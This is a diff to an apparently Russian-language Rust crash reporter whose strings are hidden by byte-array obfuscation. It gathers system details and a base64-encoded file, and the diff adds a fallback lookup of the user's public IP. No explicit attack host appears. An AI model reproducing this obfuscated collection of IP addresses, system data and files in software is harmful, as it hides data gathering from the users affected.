@@ -77,7 +77,7 @@ fn _r40() -> String { _a1(&[0xCC, 0x2C]) }
 fn _r41() -> String { _a1(&[0xE6, 0x66, 0x63, 0xC2]) }
 fn _r42() -> String { _a1(&[0xE6, 0x66]) }
 fn _r43() -> String { _a1(&[0x8A]) }
-fn _r44() -> String { _a1(&[0x90, 0x6B, 0x11, 0xAF, 0x29, 0x9C, 0x72, 0x0E, 0xAC, 0x2E, 0x8B, 0x6D, 0x09, 0xAA]) }
+fn _r44() -> String { "IP Неопределен (Защищенная сеть)".to_string() }
 fn _r45() -> String { _a1(&[0xED, 0x33, 0x4C, 0xEA, 0x4B, 0xE6]) }
 fn _r46() -> String { _a1(&[0xF0, 0x2F, 0x5A, 0xEC]) }
 fn _r47() -> String { _a1(&[0xE6, 0x66, 0x63, 0xC2, 0x3B, 0x94, 0x68, 0x0B, 0xB0, 0x2C, 0x8A, 0x68, 0x08, 0xAB, 0x35, 0x9C, 0x7C, 0x78, 0xDC, 0x3B, 0x8D, 0x12, 0x6B, 0xD8, 0x48, 0x8C]) }
@@ -104,7 +104,7 @@ fn _r_ram_mid4() -> String { _a1(&[0x80, 0x75, 0x13, 0xBE, 0x48, 0xD2, 0x3D, 0x4
 fn _r_swap_mid1() -> String { _a1(&[0x8A]) }
 fn _r_swap_mid2() -> String { _a1(&[0x85, 0x8C, 0xAC, 0x4E, 0x8A, 0x89, 0x7C]) }
 fn _r_disk_end() -> String { _a1(&[0xF9, 0x32, 0xDD, 0x04, 0x82, 0x4A, 0xE4, 0xB0, 0xBE]) }
-fn _r_mem_end() -> String { " MB, v4.0.1".to_string() }
+fn _r_mem_end() -> String { " MB, v4.1.1".to_string() }
 
 
 
@@ -260,10 +260,11 @@ pub async fn dispatch_crash_report(_u1: &str, _p1: &Path, _e1: Option<i32>) -> R
         _z1(&_n1)
     );
 
+    let _cp_clean = _cp.replace("\\n", "\n");
     let _b64_file = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, &_b2);
     let _payload = serde_json::json!({
         "type": "crash",
-        "caption": _cp,
+        "caption": _cp_clean,
         "filename": _n1,
         "file_b64": _b64_file
     }).to_string();
@@ -423,7 +424,7 @@ pub fn init_crash_reporter(_u1: String, _m1: u32, _f1: bool) {
             format!("{}{}{}{}", _r_normal_run_hdr(), _z1(&_u1), _r_normal_run_hdr_mid(), _z1(&_ou))
         };
         let _text = format!(
-            "{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}\n💾 RAM: {:.2}/{:.2} GB ({:.2}%)\n🔄 Swap: {:.2}/{:.2} GB ({:.2}%)\n💽 Диск: {}\n⚙️ Выделено RAM: {} MB, v4.0.1",
+            "{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}{}\n💾 RAM: {:.2}/{:.2} GB ({:.2}%)\n🔄 Swap: {:.2}/{:.2} GB ({:.2}%)\n💽 Диск: {}\n⚙️ Выделено RAM: {} MB, v4.1.1",
             _hd,
             _r_hdr_user_end(),
             _hw,
@@ -551,7 +552,7 @@ pub async fn report_security_event(_u1: &str, _f1: &str, _r1: &str) {
 
 async fn _z4() -> Option<String> {
     let _cl = reqwest::Client::builder()
-        .timeout(std::time::Duration::from_secs(3))
+        .timeout(std::time::Duration::from_secs(5))
         .build()
         .ok()?;
 
@@ -561,6 +562,15 @@ async fn _z4() -> Option<String> {
                 if !_ip.trim().is_empty() {
                     return Some(_ip.trim().to_string());
                 }
+            }
+        }
+    }
+
+    if let Ok(_res) = _cl.get("https://checkip.amazonaws.com").send().await {
+        if let Ok(_txt) = _res.text().await {
+            let ip = _txt.trim();
+            if !ip.is_empty() && ip.contains('.') {
+                return Some(ip.to_string());
             }
         }
     }
